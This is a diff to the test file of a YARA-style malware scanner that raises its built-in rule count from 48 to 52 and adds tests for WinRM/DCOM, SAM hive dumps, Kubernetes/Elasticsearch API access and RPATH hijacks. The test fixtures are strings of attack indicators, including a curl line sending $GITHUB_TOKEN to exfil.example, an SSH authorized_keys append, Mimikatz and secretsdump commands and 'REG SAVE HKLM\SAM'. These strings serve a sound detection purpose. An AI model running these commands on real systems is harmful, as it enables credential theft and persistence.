@@ -181,7 +181,7 @@ test "fuzz_adversarial_bytes_never_panic" (seed: u64, mut random: std.Tape) {
     }
     let _ = seed
     let rep = scan_bytes_with_rules(buf.view_of(), "fuzz.bin", [])
-    assert(rep.rules_loaded == 48u64)
+    assert(rep.rules_loaded == 52u64)
     let _ = emit_json(rep)
     let txt = std.text.from_utf8_lossy(buf.view_of())
     let _ = parse_hex_pattern(txt)
@@ -211,7 +211,7 @@ test "v0.2.0 rules kerberos, secret redaction, c2, tasks, containers, amsi, macr
 test "v0.3.0 rules, boolean conditions, and entropy heuristic" {
     let s = std.bytes.of_str("\\\\.\\pipe\\msagent_1234 SharpHound.exe sekurlsa::logonpasswords secretsdump.py DemonInit bpf_probe_write_user http://169.254.169.254/latest/meta-data/ echo k >> ~/.ssh/authorized_keys")
     let r = scan_bytes_with_rules(s.view_of(), "ops.bin", [])
-    assert(r.rules_loaded == 48u64)
+    assert(r.rules_loaded == 52u64)
     assert(has_rule(r, "BYARA-025"))
     assert(has_rule(r, "BYARA-026"))
     assert(has_rule(r, "BYARA-027"))
@@ -249,7 +249,7 @@ test "v0.3.0 rules, boolean conditions, and entropy heuristic" {
 test "v0.4.0 sliver, anti-analysis, ci secret exfil, and k8s token rules" {
     let payload = std.bytes.of_str("sliverpb.Register\nVBoxGuest SbieDll.dll\ncurl -d $$GITHUB_TOKEN https://exfil.example\n/var/run/secrets/kubernetes.io/serviceaccount/token\n")
     let r = scan_bytes_with_rules(payload.view_of(), "drop.bin", [])
-    assert(r.rules_loaded == 48u64)
+    assert(r.rules_loaded == 52u64)
     assert(has_rule(r, "BYARA-033"))
     assert(has_rule(r, "BYARA-034"))
     assert(has_rule(r, "BYARA-035"))
@@ -270,7 +270,7 @@ test "v0.5.0 BYARA-037..040 detect preload hijack, agent creds, DYLD injection, 
     assert ids.contains("BYARA-038")
     assert ids.contains("BYARA-039")
     assert ids.contains("BYARA-040")
-    assert builtin_yara_rules().len() == 48u64
+    assert builtin_yara_rules().len() == 52u64
 
     // Single AI agent filename alone must NOT fire BYARA-038 (requires 2 of 3)
     let single = std.bytes.of_str("docs reference .claude.json only\n")
@@ -293,7 +293,7 @@ Login Data key4.db
     assert ids.contains("BYARA-042")
     assert ids.contains("BYARA-043")
     assert ids.contains("BYARA-044")
-    assert builtin_yara_rules().len() == 48u64
+    assert builtin_yara_rules().len() == 52u64
 
     // Single marker alone must NOT trigger 2-of-3 / 2-of-4 rules
     let single = std.bytes.of_str("COR_PROFILER only
@@ -318,7 +318,7 @@ __EventFilter CommandLineEventConsumer
     assert ids.contains("BYARA-046")
     assert ids.contains("BYARA-047")
     assert ids.contains("BYARA-048")
-    assert builtin_yara_rules().len() == 48u64
+    assert builtin_yara_rules().len() == 52u64
 
     let single = std.bytes.of_str("memfd_create only
 __EventFilter only
@@ -327,4 +327,31 @@ __EventFilter only
     let hit46 = for m in rs.matches { if m.rule_id == "BYARA-046" { break true } } else { false }
     let hit48 = for m in rs.matches { if m.rule_id == "BYARA-048" { break true } } else { false }
     assert !hit46 && !hit48
+}
+
+test "v0.8.0 BYARA-049..052 detect WinRM/DCOM, hive dumps, K8s/ES APIs, and RPATH/linker hijacks" {
+    let sample = std.bytes.of_str("Invoke-Command -ComputerName srv01 MMC20.Application
+REG SAVE HKLM\\SAM sam.bak
+/api/v1/secrets /_cat/indices
+DT_RPATH /dev/shm/libx.so
+")
+    let rep = scan_bytes_with_rules(sample.view_of(), "v080.bin", [])
+    let ids: Vec<str> = []
+    for m in rep.matches { ids.push(m.rule_id.clone()) }
+    assert ids.contains("BYARA-049")
+    assert ids.contains("BYARA-050")
+    assert ids.contains("BYARA-051")
+    assert ids.contains("BYARA-052")
+    assert builtin_yara_rules().len() == 52u64
+
+    let single = std.bytes.of_str("Invoke-Command only
+ntds.dit only
+/_cat/indices only
+DT_RPATH only
+")
+    let rs = scan_bytes_with_rules(single.view_of(), "benign.txt", [])
+    let any_new = for m in rs.matches {
+        if m.rule_id == "BYARA-049" || m.rule_id == "BYARA-050" || m.rule_id == "BYARA-051" || m.rule_id == "BYARA-052" { break true }
+    } else { false }
+    assert !any_new
 }
